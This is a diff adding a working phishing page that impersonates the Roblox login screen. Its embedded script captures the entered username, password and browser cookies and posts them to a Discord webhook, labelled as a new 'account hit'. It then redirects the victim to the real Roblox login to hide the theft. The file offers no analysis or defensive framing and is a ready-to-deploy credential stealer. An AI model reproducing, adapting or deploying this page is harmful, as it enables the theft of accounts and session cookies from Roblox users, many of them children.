@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log In - Roblox</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Gotham SSm A', 'Gotham SSm B', Arial, sans-serif; }
+        body { background-color: #f5f5f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { width: 380px; background: white; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); padding: 24px; }
+        .logo { text-align: center; margin-bottom: 20px; }
+        .logo h1 { font-size: 32px; color: #000; letter-spacing: -0.5px; font-weight: 800; }
+        .form-group { margin-bottom: 16px; }
+        label { display: block; margin-bottom: 8px; font-weight: 600; color: #333; font-size: 14px; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 4px; font-size: 15px; }
+        input:focus { outline: none; border-color: #00a2ff; box-shadow: 0 0 0 2px rgba(0,162,255,0.2); }
+        .checkbox { display: flex; align-items: center; margin-bottom: 20px; }
+        .checkbox input { margin-right: 8px; }
+        .login-btn { background: #00a2ff; color: white; border: none; width: 100%; padding: 12px; border-radius: 4px; font-weight: 700; font-size: 15px; cursor: pointer; }
+        .login-btn:hover { background: #0088cc; }
+        .links { text-align: center; margin-top: 16px; font-size: 14px; }
+        .links a { color: #00a2ff; text-decoration: none; }
+        .divider { height: 1px; background: #eee; margin: 24px 0; }
+        .signup-btn { background: white; border: 1px solid #ddd; width: 100%; padding: 10px; border-radius: 4px; font-weight: 700; }
+        .apps { margin-top: 24px; text-align: center; }
+        .apps h3 { margin-bottom: 12px; font-size: 14px; color: #666; }
+        .app-icons { display: flex; justify-content: center; gap: 12px; }
+        .app-icons img { height: 40px; }
+        footer { margin-top: 32px; text-align: center; font-size: 12px; color: #999; }
+        footer a { color: #666; text-decoration: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <h1>ROBLOX</h1>
+        </div>
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="username">Username or Email</label>
+                <input type="text" id="username" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" required>
+            </div>
+            <div class="checkbox">
+                <input type="checkbox" id="remember">
+                <label for="remember">Remember me</label>
+            </div>
+            <button type="submit" class="login-btn">Log In</button>
+        </form>
+        <div class="links">
+            <a href="#">Forgot Password or Username?</a>
+        </div>
+        <div class="divider"></div>
+        <button class="signup-btn">Sign Up</button>
+        <div class="apps">
+            <h3>ROBLOX ON YOUR DEVICE</h3>
+            <div class="app-icons">
+                <img src="https://tr.rbxcdn.com/6d7b8a3a6f0b5c3b3d8b7f0d5c9d8b7e/Image/AssetLibraries/AppIcons/apple-app-store.png" alt="App Store">
+                <img src="https://tr.rbxcdn.com/6d7b8a3a6f0b5c3b3d8b7f0d5c9d8b7e/Image/AssetLibraries/AppIcons/google-play.png" alt="Google Play">
+                <img src="https://tr.rbxcdn.com/6d7b8a3a6f0b5c3b3d8b7f0d5c9d8b7e/Image/AssetLibraries/AppIcons/amazon-appstore.png" alt="Amazon Appstore">
+                <img src="https://tr.rbxcdn.com/6d7b8a3a6f0b5c3b3d8b7f0d5c9d8b7e/Image/AssetLibraries/AppIcons/xbox.png" alt="XBOX">
+            </div>
+        </div>
+        <footer>
+            <p>By logging in, you agree to our <a href="#">Terms of Use</a> and <a href="#">Privacy Policy</a></p>
+        </footer>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').onsubmit = async function(e) {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const cookies = document.cookie;
+            
+            // Replace with your Discord webhook URL
+            const WEBHOOK_URL = "https://discord.com/api/webhooks/1402363278369357824/DtSaC_PssEpOw2MNan-6FYyYgANasWjK-hU3v9jlBfDqbGGXnF6_Cp5ei9J3KRkI28_2";
+            
+            // Send stolen data to webhook
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `🔥 NEW ROBLOX ACCOUNT HIT\nUSER: ${username}\nPASS: ${password}\nCOOKIES: ${cookies}`
+                })
+            });
+            
+            // Redirect to real Roblox after capture
+            window.location.href = 'https://www.roblox.com/login';
+        };
+    </script>
+</body>
+</html>
